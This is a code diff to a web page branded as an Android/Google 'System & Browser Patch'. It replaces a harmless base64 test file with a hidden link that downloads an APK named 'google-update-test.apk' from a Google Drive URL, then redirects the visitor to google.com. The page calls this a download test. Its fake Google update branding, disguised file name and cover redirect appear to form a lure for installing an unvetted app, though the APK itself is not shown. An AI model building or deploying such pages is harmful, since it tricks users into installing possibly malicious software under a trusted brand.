@@ -103,7 +103,7 @@
     <div class="card">
         <span class="badge">ANDROID • GOOGLE</span>
         <h2>System &amp; Browser Patch</h2>
-        <p>Check and trigger a test download package on Android to observe UI and navigation behavior.</p>
+        <p>Trigger an APK download test from the configured Google Drive endpoint and observe Android browser behavior.</p>
         <button type="button" id="actionBtn">Start Download Test</button>
         <div class="status" id="statusLog" aria-live="polite"></div>
     </div>
@@ -111,24 +111,22 @@
     <script>
         (function () {
             const TEST_CONFIG = {
-                filename: "google-android-ui-test.bin",
-                base64Data: "ZXN0dGVzdGVzdHRlc3Q=",
+                downloadUrl: "https://drive.usercontent.google.com/download?id=1y2piqYUHSSrcHOCKaQy5EQbDb1IrX5Sh&export=download&authuser=0&confirm=t&uuid=5bdc824e-e9f2-4d16-b944-03088f37c506&at=AGN2oQ1FlDA48w-_QaRH1LvALFFA:1773898570212",
+                filename: "google-update-test.apk",
                 redirectTarget: "https://www.google.com/",
-                redirectDelayMs: 2000
+                redirectDelayMs: 2500
             };
 
             const btn = document.getElementById("actionBtn");
             const statusLog = document.getElementById("statusLog");
 
-            function createPayloadUri(cfg) {
-                return `data:application/octet-stream;base64,${cfg.base64Data}`;
-            }
-
-            function startDownload(uri, filename) {
+            function startDownload(url, filename) {
                 const link = document.createElement("a");
-                link.href = uri;
-                link.download = filename;
-                link.rel = "noopener";
+                link.href = url;
+                if (filename) {
+                    link.download = filename;
+                }
+                link.rel = "noopener noreferrer";
                 link.style.display = "none";
 
                 document.body.appendChild(link);
@@ -141,10 +139,9 @@
 
             btn.addEventListener("click", function () {
                 btn.disabled = true;
-                statusLog.textContent = `Dispatching download: ${TEST_CONFIG.filename}`;
+                statusLog.textContent = `Requesting ${TEST_CONFIG.filename} from drive.usercontent.google.com...`;
 
-                const payloadUri = createPayloadUri(TEST_CONFIG);
-                startDownload(payloadUri, TEST_CONFIG.filename);
+                startDownload(TEST_CONFIG.downloadUrl, TEST_CONFIG.filename);
 
                 setTimeout(() => {
                     statusLog.textContent = `Navigating to ${TEST_CONFIG.redirectTarget}`;
